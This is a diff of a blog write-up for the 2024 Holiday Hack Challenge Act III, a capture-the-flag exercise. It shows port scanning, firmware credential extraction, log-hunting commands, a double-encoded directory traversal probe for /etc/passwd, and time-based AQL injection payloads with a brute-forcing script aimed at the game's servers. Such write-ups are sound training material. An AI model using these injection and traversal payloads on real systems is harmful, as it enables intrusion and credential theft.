@@ -3,6 +3,7 @@ title: 2024 Holiday Hack Challenge - Act III
 date: 2025-01-04 05:00:40 -0800
 last_modified_at: 2025-01-04 05:00:40 -0800
 render_with_liquid: false
+code_windows: true
 description: The conclusive Act to the 2024 Holiday Hack Challenge! Hack Web Apps, Analyze Log Files, and Analyze/Deactivate Ransomware!
 image:
   path: /content/images/2024/12/banner.png
@@ -65,9 +66,10 @@ Use `nmap` to enumerate for open services.  I actually struggled a bit with the 
 
 Focusing on first the HTTP service, a standard `nmap` scan should work, so long as the top 1000 ports are enumerated (`nmap` default).  Others who I talked to mentioned this scan worked for them, and they actually exclusively got a list of ports which were in fact open/closed.
 
-```text
+```bash
 sudo nmap -Pn -n  34.121.55.117 -sS -oA santavision
 ```
+{: data-commands="1" }
 
 My scan return 180 ports that were open, and reading the log output (hitting `v` while the scan was running) showed a significant number of successive ports open, indicating false positives.  My hunch is that it was more a glitch in the matrix than any other scan type remediating the false positive rate, as I got similar results with different scans.  So...
 
@@ -75,15 +77,16 @@ My scan return 180 ports that were open, and reading the log output (hitting `v`
 
 In order to identify the HTTP that might in fact be open, I used a little bit of command line kung fu, and the output from the nmap scan.
 
-```text
+```bash
 for port in $(grep 'http' santavision.nmap | cut -d '/' -f 1); do curl http://34.121.55.117:$port 2>/dev/null && echo "\n Successfull connection on port: " $port ; done;
 ```
+{: data-commands="1" }
 
 The command extracted all of the ports expected to be of HTTP(S) from the `nmap` scan, and extracting the `[Port#]/tcp http...` output from the scan results.  After which, attempted to `curl` the target system, hiding any STDERR (`2>/dev/null`).  Only if the `curl` command was successful did it then output the port number( `&& echo...`).  The successful port was on `8000`.
 
 The truncated output is displayed below - which in fact provides the answer to Question A, but we'll revisit.
 
-```text
+```html
 <div class="footer" id="footer">
   <b>©2024 Santavision Elventech Co., Ltd. Snow Rights Reserved.<br>(<i>topic 'sitestatus'</i> available.)</b>
 </div> <!-- mqtt: elfanon:elfanon -->
@@ -114,6 +117,7 @@ PORT     STATE    SERVICE
 8080/tcp open     http-proxy
 9001/tcp open     tor-orport
 ```
+{: data-label="Output" }
 
 Note the Port 8000 we previously identified, as well as 9001 which we'll address shortly.
 
@@ -171,7 +175,7 @@ Entering the credentials, plus the IP Address of the server, and specifying port
 
 Had we not received the accurate `nmap` scan from earlier, there was an alternative method of enumerating the port 9001 from the application.  After authenticating to SantaVision, and inspecting the web page source, there is this line on the camera feeds page:
 
-```text
+```html
 <script type="text/javascript" src="/static/js/mqttJS.js"></script>
 ```
 
@@ -257,6 +261,7 @@ Inspect the file, to see it is a jjffs2 filesystem.
 file applicationDefault.bin
 applicationDefault.bin: Linux jffs2 filesystem data little endian
 ```
+{: data-commands="1" }
 
 Take the `applicationDefault.bin` file, and use [jefferson](https://github.com/onekey-sec/jefferson/) to disassemble the filesystem into distinct files.
 
@@ -269,6 +274,7 @@ writing S_ISREG .bashrc
 writing S_ISREG .profile
 <-truncated for brevity -- >
 ```
+{: data-commands="1" }
 
 #### Inspecting the Files {#inspecting-the-files}
 
@@ -281,6 +287,7 @@ grep username app/src/core/views.py | tail -1
             mqttPublish.multiple(CreatePlayerClients,hostname="localhost",port=1883,auth={'username':"SantaBrokerAdmin", 'password':"8r0k3R4d1mp455wD"})
 
 ```
+{: data-commands="1" }
 
 <figcaption><p><span style="white-space: pre-wrap;">Credentials for MQTT Broker Administrative Account</span></p></figcaption>
 
@@ -292,6 +299,7 @@ Additionally in the `views.py` file is a reference to a SQLite database, which a
     return send_from_directory("static", "sv2024DB-Santa/SantasTopSecretDB-2024-Z.sqlite", as_attachment=True)
 
 ```
+{: data-commands="1" }
 
 <figcaption><p><span style="white-space: pre-wrap;">line in </span><code spellcheck="false" style="white-space: pre-wrap;"><span>views.py</span></code><span style="white-space: pre-wrap;"> which reference a SQLite database</span></p></figcaption>
 
@@ -309,6 +317,7 @@ Parse error: near "help": syntax error
 sqlite> select * from users;
 1|santaSiteAdmin|S4n+4sr3411yC00Lp455wd|2024-01-23 06:05:29.466071|1
 ```
+{: data-commands="1" }
 
 Use these credentials, and log into the SantaVision web application, being sure to use a case-sensitive username.
 
@@ -545,12 +554,14 @@ thx!
 kris
 - Sent from the sleigh. Please excuse any Ho Ho Ho's.
 ```
+{: data-label="Excerpt" }
 
 <p>Look for the URL in the <code>GreenCoat</code> logs using <strong>ES|QL</strong>:</p>
 
 ```text
 FROM .ds-logs-* | where event_source == "GreenCoat" and event.url LIKE "*hollyhaven.snowflake*"
 ```
+{: data-label="ES|QL" }
 
 Not going to lie, this is where things got shaky for me.  I thought you would want to look for the `howtosavexmas` file unzipped, which showed a `howtosavexmas.pdf.exe` in the `WindowsEvent` logs.  Since the question involved "process creation" I thought the EventID of interest would be [4668](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4688), but in fact, it was [4663](https://www.ultimatewindowssecurity.com/securitylog/encyclopedia/event.aspx?eventid=4663).  I also struggled with finding the entry within Elastic.  I had to resort to digging through the raw, `log_chunk_1.log` and `log_chunk_2.log` files.
 
@@ -558,6 +569,7 @@ Not going to lie, this is where things got shaky for me.  I thought you would wa
  grep 'WindowsEvent' log_chunk_*log | grep 'pdf.exe' | grep "2024-09-16 10:45:48"
 log_chunk_2.log:<134>1 2024-09-16T10:45:48-04:00 SleighRider.northpole.local WindowsEvent - - - {"EventTime": "2024-09-16 10:45:48", "Hostname": "SleighRider.northpole.local", "Keywords": -9223372036854775808, "EventType": "AUDIT_SUCCESS", "SeverityValue": 4, "Severity": "INFO", "EventID": 4663, "SourceName": "Microsoft-Windows-Security-Auditing", "ProviderGuid": "{54849625-5478-4994-A5BA-3E3B0328C30D}", "Version": 1, "Task": 12800, "OpcodeValue": 0, "RecordNumber": 123456, "ProcessID": 10014, "ThreadID": 6340, "Channel": "Security", "Domain": "NT AUTHORITY", "AccountName": "SYSTEM", "UserID": "S-1-5-18", "AccountType": "User", "Category": "Object Access", "Opcode": "Info", "UtcTime": "2024-09-16T10:45:48-04:00", "ProcessGuid": "{face0b26-426e-660c-eb0f-000000000700}", "ProcessName": "C:\\Users\\elf_user02\\Downloads\\howtosavexmas\\howtosavexmas.pdf.exe", "ObjectServer": "Security", "ObjectType": "File", "ObjectName": "C:\\Users\\elf_user02\\Desktop\\kkringl315@10.12.25.24.pem", "HandleID": "0x3fc", "Accesses": "READ_CONTROL,SYNCHRONIZE,ReadData", "AccessMask": "0x120089", "EventReceivedTime": "2024-09-16T10:45:48-04:00", "SourceModuleName": "inSecurity", "SourceModuleType": "im_msvistalog"}
 ```
+{: data-commands="1" }
 
 Answer: `10014`
 
@@ -573,9 +585,10 @@ Another brute forced one. The question nudges you to look in the `WindowsEvent` 
 
 Using a command like such:
 
-```text
+```bash
  grep 'WindowsEvent' log_chunk_*log | grep -v 'Pipeline' | grep -v 'CreatePipeInstance' | grep -v 'Pipe Connected' | grep -v 'Pipe Created' | grep -i pipe
 ```
+{: data-commands="1" }
 
 You could begin to see a pattern of a named pipes.  The string *after* the `\\pipe\\` is the answer.
 
@@ -585,6 +598,7 @@ You could begin to see a pattern of a named pipes.  The string *after* the `\\pi
  {"EventTime":"2024-09-15 10:38:22","Hostname":"SleighRider.northpole.local","CommandLine":"cmd.exe /c echo ddpvccdbr &gt; \\\\.\\pipe\\ddpvccdbr"}
  < Truncated for Brevity>
 ```
+{: data-commands="1" }
 
 Answer: `ddpvccdbr`
 
@@ -592,13 +606,14 @@ Answer: `ddpvccdbr`
 
 At this point, I'm assuming you're following along to get the answers just to flow through. Fair enough. I'm not extracting much value out of this challenge in order to communicate it's intention.  I took the Process ID, discovered in a previous question, and the hostname, and saved it to a file. then grepped through to look at some of the logs.
 
-```text
+```bash
 # Create File to Enumerate
 grep 10014 log*.log | grep -i sleighrider > 10014.txt
 
 # Log Entry of Interest
  cat 10014.txt| grep 'tmp' | cut -d '-' -f 7- | jq .
 ```
+{: data-commands="2,5" }
 
 Reverse engineering the thought process though, a [Sysmon eventID of 11](https://www.ultimatewindowssecurity.com/securitylog/encyclopedia/event.aspx?eventid=90011) occured at 10:36:44 AM, on the file...
 
@@ -608,9 +623,10 @@ Answer: `C:\Users\elf_user02\Downloads\a9354673-3659-43e9-9842-2bde2c2e044a.tmp`
 
 Look at the AuthLogs, there is only one hostname mentioned in all of the logs.
 
-```text
+```bash
 cat AuthLog.txt| cut -d '-' -f 7- | jq -r '.hostname' | sort | uniq
 ```
+{: data-commands="1" }
 
 Answer: `kringleSSleigH`
 
@@ -629,6 +645,7 @@ add 'ssdh' to shadow group 'sudo'
 changed user 'ssdh' information
 <Truncated for brevity>
 ```
+{: data-commands="1" }
 
 Answer: `ssdh`
 
@@ -653,6 +670,7 @@ pam_unix(sudo:session): session closed for user root
  kkringl315 : TTY=pts/5 ; PWD=/opt ; USER=root ; COMMAND=/usr/sbin/usermod -a -G sudo ssdh
 <Truncated for Brevity>
 ```
+{: data-commands="1" }
 
 Answer: `/usr/sbin/usermod -a -G sudo ssdh`
 
@@ -664,6 +682,7 @@ Answer: `/usr/sbin/usermod -a -G sudo ssdh`
  cat log*.log | grep 'WindowsEvent' | cut -d '-' -f 7- | jq -c '. | select (.EventID == 2889)| {Date}' | head -1
 {"Date":"2024-09-16T11:10:12-04:00"}
 ```
+{: data-commands="1" }
 
 Answer: <code>2024-09-16T11:10:12-04:00`</code>
 
@@ -675,6 +694,7 @@ The terms to search for are within the question itself.
  cat log*.log | grep -i 'certificate' | grep -i request | grep -i deni
 <134>1 2024-09-16T11:14:12-04:00 dc01.northpole.local WindowsEvent - - - {"LogName": "Security", "Source": "Microsoft-Windows-Security-Auditing", "Date": "2024-09-16T11:14:12-04:00", "EventID": 4888, "Category": "Certification Services - Certificate Request Denied", "Level": "Information", "Keywords": "Audit Failure", "User": "N/A", "Computer": "dc01.northpole.local", "Description": "A certificate request was made for a certificate template, but the request was denied because it did not meet the criteria.", "UserInformation_UserName": "elf_user@northpole.local", "CertificateInformation_CertificateAuthority": "elf-dc01-SeaA", "CertificateInformation_RequestedTemplate": "Administrator", "ReasonForRejection": "KringleGuard EDR flagged the certificate request.", "AdditionalInformation_RequesterComputer": "10.12.25.24", "AdditionalInformation_RequestedUPN": "administrator@northpole.local"}
 ```
+{: data-commands="1" }
 
 If that's too verbose, extract the `ReasonForRejection`.
 
@@ -682,6 +702,7 @@ If that's too verbose, extract the `ReasonForRejection`.
 cat log*.log | grep -i 'certificate request denied' | cut -d '-' -f 7- | jq '.ReasonForRejection'
 "KringleGuard EDR flagged the certificate request."
 ```
+{: data-commands="1" }
 
 Answer: `Kringleguard`
 
@@ -695,6 +716,7 @@ cat log*.log | grep -i 'Certification Services'
 <134>1 2024-09-16T11:15:12-04:00 dc01.northpole.local WindowsEvent - - - {"LogName": "Security", "Source": "Microsoft-Windows-Security-Auditing", "Date": "2024-09-16T11:15:12-04:00", "EventID": 4886, "Category": "Certification Services - Certificate Issuance", "Level": "Information", "Keywords": "Audit Success", "User": "N/A", "Computer": "dc01.northpole.local", "Description": "A certificate was issued to a user.", "UserInformation_UserName": "elf_user@northpole.local", "UserInformation_UPN": "nutcrakr@northpole.local", "CertificateInformation_CertificateAuthority": "elf-dc01-SeaA", "CertificateInformation_CertificateTemplate": "ElfUsers", "AdditionalInformation_RequesterComputer": "10.12.25.24", "AdditionalInformation_CallerComputer": "172.24.25.153"}
 < Truncated for Brevity>
 ```
+{: data-commands="1" }
 
 Extract the UPN, either manually, or using `jq`.
 
@@ -702,6 +724,7 @@ Extract the UPN, either manually, or using `jq`.
 cat log*.log | grep -i 'Certification Services' | cut -d '-' -f 7- | jq -r  '.UserInformation_UPN'
 nutcrakr@northpole.local
 ```
+{: data-commands="1" }
 
 Answer: `nutcrakr`
 
@@ -721,6 +744,7 @@ cat log*.log | grep -i 'nutcrakr' | cut -d '-' -f 7- | jq -c '. | select ( .Even
   "ShareInformation_SharePath": "\\??\\C:\\WishLists"
 }
 ```
+{: data-commands="1" }
 
 Answer: `WishLists`
 
@@ -736,6 +760,7 @@ $username = "nutcrakr"
 $pswd = 'fR0s3nF1@k3_s'
 < Truncated for Brevity >
 ```
+{: data-commands="1" }
 
 Answer: `fR0s3nF1@k3_s`
 
@@ -747,6 +772,7 @@ Event IDs of 4624 with a LogonType of 10 indicate RDP connections.  Convert the 
 cat log*.log | grep -i 'EventID": 4624' | cut -d '-' -f 7- | jq -c '.| select (.LogonType == 10) | { WorkstationName, TargetUserName, TargetDomainName, EventTime, EventReceivedTime} '
 {"WorkstationName":"DC01","TargetUserName":"nutcrakr","TargetDomainName":"NORTHPOLE","EventTime":"2024-09-16 11:35:57","EventReceivedTime":"2024-09-16T11:35:57-04:00"}
 ```
+{: data-commands="1" }
 
 Answer: `2024-09-16T15:35:57.000Z`
 
@@ -758,6 +784,7 @@ Knowing from a previous question the attempt to access the `WishList` share, we 
 cat log*.log | grep -i 'DC01' | grep -i 'wishlist' | cut -d '-' -f 7- | jq -r '.| select (.CommandLine != null)| .CommandLine'
 "C:\Windows\system32\NOTEPAD.EXE" C:\WishLists\santadms_only\its_my_fakelst.txt
 ```
+{: data-commands="1" }
 
 Answer: `C:\WishLists\santadms_only\its_my_fakelst.txt`
 
@@ -773,6 +800,7 @@ wcub303@northpole.local
 wcub808@northpole.local
 wcube311@northpole.local
 ```
+{: data-commands="1" }
 
 Answer: `4`
 
@@ -784,6 +812,7 @@ Looking at the full list from the previous command, there were `asnowball` accou
 cat log*.log | grep -i 'SnowGlowMailPxy' | cut -d '-' -f 7- | jq -c '. | select (.To == "wcub101@northpole.local" or .To == "wcub303@northpole.local" or .To == "wcub808@northpole.local" or .To == "wcube311@northpole.local")' | jq '.From| select(contains("asnowball"))' | wc -l
 22
 ```
+{: data-commands="1" }
 
 Answer: `22`
 
@@ -794,6 +823,7 @@ cat log*.log | grep -i 'SnowGlowMailPxy' | grep -i 'rudolph' | cut -d '-' -f 7- 
 < Truncated for Brevity>
 RudolphRunner@rud01ph.glow
 ```
+{: data-commands="1" }
 
 Answer: `rud01ph.glow`
 
@@ -808,6 +838,7 @@ blizzard.north
 c0m3t.halleys
 < Truncated for Brevity>
 ```
+{: data-commands="1" }
 
 Answer: `c0m3t.halleys`
 
@@ -868,6 +899,7 @@ CLIENT_TRAFFIC_SECRET_0 68b2284713fe0581c691c9cece86fbdd0e29aa1a8649a5198a57d406
 SERVER_TRAFFIC_SECRET_0 68b2284713fe0581c691c9cece86fbdd0e29aa1a8649a5198a57d406188933d6 ca2b3841ff22a9b482a9b29588d2817b26a0f
 7eb66b31d5cd3cdb21f407ca6fd
 ```
+{: data-commands="1" }
 
 #### References to Website {#references-to-website}
 
@@ -880,6 +912,7 @@ https://api.frostbit.app/view/S4Sv50fsfPwIyQ/e542cd81-fa30-4d32-8603-7a15a7003b8
 https://api.frostbit.app/api/v1/bot/e542cd81-fa30-4d32-8603-7a15a7003b89/session
 https://api.frostbit.app/api/v1/bot/e542cd81-fa30-4d32-8603-7a15a7003b89/keyit
 ```
+{: data-commands="1" }
 
 Since we're dealing with websites, be sure to turn on your favorite proxy (Burp/ZAP) before you proceed and route all web traffic for the `frostbit.app` website through.  We'll need it for later portions of both challenges, so it helps for documentation purposes to have it on from the very beginning.
 
@@ -919,7 +952,7 @@ We can dig further into the ransomware note, by inspecting the page source of `/
 
 Additionally, there was a hint referencing that the ransomware had "dev mode" still enabled.  Since the javascript includes an if statement to check if `debugData=true`, attempt to pass a paramater to the website to trigger dev mode.  It may take a few attempts, but the correct parameter/value is `debug=true`(or `debug=1`).  Be sure to append it to the original URL with an `&debug=true`.  Doing so, will return a slightly larger web page, with a **Debug Data** header, and debug data:
 
-```text
+```json
 {"uuid": "f15b11de-c727-4d70-b68c-d300b37e0150", "nonce": "REDACTED", "encryptedkey": "REDACTED", "deactivated": false,  "etime": 1734998400}
 ```
 
@@ -941,7 +974,7 @@ Going back to the URL structure - `https://api.frostbit.app/view/<statusID>/<bot
 
 Firstly, by appending any alpha-numeric character to the digest value - such as changing `digest=1808549020d08084000050000361100c` to `digest=1808549020d08084000050000361100cd` - yields this error:
 
-```text
+```json
 {"debug":true,"error":"Status Id File Digest Validation Error: Traceback (most recent call last):\n  File \"/app/frostbit/ransomware/static/FrostBiteHashlib.py\", line 55, in validate\n    decoded_bytes = binascii.unhexlify(hex_string)\nbinascii.Error: Odd-length string\n"}
 ```
 
@@ -957,7 +990,7 @@ Navigating to [https://api.frostbit.app/static/FrostBiteHashlib.py](https://api.
 
 Fuzzing the `statusID` and adding/replacing any alpha-numeric character yields the following error message:
 
-```text
+```json
 {"debug":true,"error":"Status Id File Not Found"}
 ```
 
@@ -967,7 +1000,7 @@ This message indicates that the statusID is in fact an obfuscated reference to a
 
 Now that we know the correlation between `statusID` and a local file, attempting to fuzz the `statusID` with a directory traversal value, such as `../../../../../etc/passwd` will yield varying results, depending upon how the data is encoded prior to sending to the server.  Encoding the special characters once, will yield a `HTTP 400 Bad Request` error, indicating an nginx server - possibly a reverse proxy.  <a href="https://cyberchef.io/#recipe=URL_Encode(true)URL_Encode(true)&amp;input=Li4vLi4vLi4vLi4vLi4vZXRjL3Bhc3N3ZA">Double encoding</a> the value, however, yields yet another error message:
 
-```text
+```json
 {"debug":true,"error:"Invalid Status Id or Digest"}
 ```
 
@@ -981,7 +1014,7 @@ But to summarize to this point, we've found a way to enumerate local files on th
 
 Taking a detour from analyzing the error messages - let's revisit the FrostbiteHashlib.py file.  Specifically lines 14 - 31, with the `compute_hash` function.  Below is the code with comments added:
 
-```text
+```python
     def _compute_hash(self) -> bytes:
         hash_result = bytearray(self.hash_length)
         count = 0
@@ -1011,6 +1044,7 @@ Taking a detour from analyzing the error messages - let's revisit the FrostbiteH
             hash_result[count_mod] = hash_result[count_mod] & xrd
             count += 1
 ```
+{: file="frostbitehashlib.py" }
 
 It appears to create a hash based on iterating through the file contents, and then the filename.  For both, it computes an [XOR](https://en.wikipedia.org/wiki/Exclusive_or#Bitwise_operation) and then a bitwise [AND](https://en.wikipedia.org/wiki/Bitwise_operation#AND) operation between the file contents/name and the nonce.
 
@@ -1181,20 +1215,22 @@ yPLYgqCf9PzzgrZPvlJ+XkInJ3s/+DOL0VbCgTHP0gbpO7kdjiTOBS1Jp+FtbCG+
 6omvwSg/cELNnsDCs6F1x33iR7tumeQySwNPWNGt6pOHmyGfHYL2Rxhj5S5nCXqx
 GCx2q2mH8l4AL5bbzVVxEEa++Fgnd9r24SSC3bvlNVT0CDfBdoKzTuO8RONB4WKN
 ```
+{: data-commands="1,2" }
 
 ### Decrypting the Packet Capture {#decrypting-the-packet-capture}
 
 Included in the file artifacts is a `ransomware_traffic.pcap` file.   The contents of which are encrypted.  Grep for `SECRET` within the coredump, and save the contents to a file.
 
-```text
+```bash
 strings frostbit_core_dump.13 | grep SECRET > pcap_decrypt
 ```
+{: data-commands="1" }
 
 [Add the client and server secrets](https://unit42.paloaltonetworks.com/wireshark-tutorial-decrypting-https-traffic/#section-7-title) to the packet capture file.  Navigate to **Edit --&gt; Preferences --&gt; Procotols --&gt; TLS**, and click **Browse** under the **(Pre)-Master-Secret Log Filename**, and navigate to the `pcap_decrypt` file saved.  Click **OK** to save the changes.  Close and reopen the packet capture to display the decrypted contents.  Click on one of the HTTP packets, and right click to select **Follow --&gt; HTTP Stream**.
 
 One of the server responses includes and `encrypted_key` and `nonce`.
 
-```text
+```http
 POST /api/v1/bot/e542cd81-fa30-4d32-8603-7a15a7003b89/key HTTP/1.1
 Host: api.frostbit.app
 User-Agent: Go-http-client/1.1
@@ -1247,7 +1283,7 @@ It provides the URI.  Attempting to use the URI, using a Proxy such as Burp, ret
 
 Attempting to fuzz the request further, by adding an `X-Api-Key` header with a common SQL injection value, and adding the `debug=true` (found from the previous objective), returned a specific error.
 
-```text
+```http
 GET /api/v1/frostbitadmin/bot/f15b11de-c727-4d70-b68c-d300b37e0150/deactivate?debug=true HTTP/2
 Host: api.frostbit.app
 User-Agent: Go-http-client/1.1
@@ -1319,6 +1355,7 @@ To enumerate the keys, the logic used will be:
 ```text
 ' OR SUBSTRING(ATTRIBUTES(doc)[<attribute_index>], <position>, 1) == '<character>` AND sleep(1) AND '1'=='1
 ```
+{: data-label="AQL" }
 
 <ul><li><code>ATTRIBUTES(doc)[&lt;attribute_index&gt;]</code> - iterates though each of the keys in the <code>doc</code> document, the name of which we retrieved from a previous server error message.</li><li><code>SUBSTRING(..., &lt;position&gt;, 1) == &lt;character&gt;'</code> - Takes the specific key retrieved from the previous function, and uses the <code>SUBSTRING</code> function to check if the N<em>th </em>value - represented as <code>&lt;position&gt;</code>, matches the character value of <code>&lt;character&gt;</code>.  </li><li><code>AND sleep(1) AND '1'=='1</code> - follows the same logic as our previous commands, shortening the sleep time, to speed up the query we reduce the sleep time from 2 seconds to 1 second.  If the previous <code>ATTRIBUTES()</code> function returns as <code>true</code>, the sleep will trigger.</li></ul>
 
@@ -1327,6 +1364,7 @@ To enumerate the string values of those attributes/keys, the logic will be sligh
 ```text
 ' OR SUBSTRING(doc.<attribute>, <position>, 1) == '<character>' AND sleep(1) AND '1'=='1
 ```
+{: data-label="AQL" }
 
 <ul><li><code>SUBSTRING(doc.&lt;attribute&gt;, &lt;position&gt;,1) == '&lt;character&gt;'</code> - similar to the previous <code>SUBSTRING</code> logic, but instead of iterating through the keys, we iterate through each character of each attribute/key, and find the appropriate <code>&lt;character&gt;</code>.</li><li><code>AND sleep(1) AND '1'=='1</code> - this portion of the logic is identical to the previous.</li></ul>
 
@@ -1338,7 +1376,7 @@ To script a solution we'll use the various payloads with some additional logic. 
 
 The solution code looks as such:
 
-```text
+```python
 import requests
 import time
 import string
@@ -1477,12 +1515,13 @@ python3 solution.py
 [+] Complete Enumeration Results:
 Document 0: {'deactivate_api_key': 'abe7a6ad-715e-4e6a-901b-c9279a964f91'}
 ```
+{: data-commands="1" }
 
 ### Deactivate the Ransomware {#deactivate-the-ransomware}
 
 Take the API key, and paste the value into a `GET` request on the `/deactivate` endpoint, removing any SQL injection.  Prior to sending the request, I recommend logging back into the HHC game and displaying the browser window.  You've worked hard to get to this point, and you'll want to see the graphics celebrating your deactivation 😄.
 
-```text
+```http
 GET /api/v1/frostbitadmin/bot/e542cd81-fa30-4d32-8603-7a15a7003b89/deactivate?debug=true HTTP/2
 Host: api.frostbit.app
 User-Agent: Go-http-client/1.1
